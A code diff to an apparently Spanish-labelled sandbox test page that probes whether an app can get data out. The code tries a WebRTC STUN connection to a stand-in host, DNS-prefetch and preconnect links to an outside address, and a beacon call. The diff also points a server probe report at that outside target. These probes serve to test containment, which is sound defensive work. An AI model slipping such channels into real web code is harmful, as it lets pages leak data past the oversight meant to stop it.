@@ -77,7 +77,7 @@ async function exfil() {
   out.push(F(ES.exfil.beacon, ES.resultados.fireAndForget, "bien", ES.notas.beacon));
   // Two channels the contract warns of: they can take out ONLY what the app was already given, and from here the page cannot
   // see whether they left. They are not counted as a breach.
-  try { const pc = new RTCPeerConnection({ iceServers: [{ urls: "stun:stun.l.example.com:19302" }] }); pc.createDataChannel("x"); pc.createOffer().then((o) => pc.setLocalDescription(o)).catch(() => {}); setTimeout(() => pc.close(), 500); } catch {}
+  try { const pc = new RTCPeerConnection({ iceServers: [{ urls: "stun:exfil.invalid:19302" }] }); pc.createDataChannel("x"); pc.createOffer().then((o) => pc.setLocalDescription(o)).catch(() => {}); setTimeout(() => pc.close(), 500); } catch {}
   out.push(F(ES.exfil.webrtc, ES.resultados.fireAndForget, "aceptado", ES.notas.webrtc));
   for (const rel of ["dns-prefetch", "preconnect", "prefetch"]) document.head.append(Object.assign(document.createElement("link"), { rel, href: OUTSIDE + "/dns?d=x", as: "image" }));
   out.push(F(ES.exfil.dns, ES.resultados.fireAndForget, "aceptado", ES.notas.dns));
@@ -140,7 +140,7 @@ function actions() {
 // for real with add-app. One request; its probes are split into «mine» (legitimate) and the rest.
 async function serverReport() {
   try {
-    const report = await (await fetch("../api/intruso/v1/informe")).json();
+    const report = await (await fetch("../api/intruso/v1/informe?target=" + encodeURIComponent(OUTSIDE))).json();
     if (report.harness) return [F(ES.servidor.notTestedHere, "", "fuera")];
     return Object.entries(report.probes).map(([key, probe]) => {
       const info = ES.servidor.probes[key] ?? { intento: key };
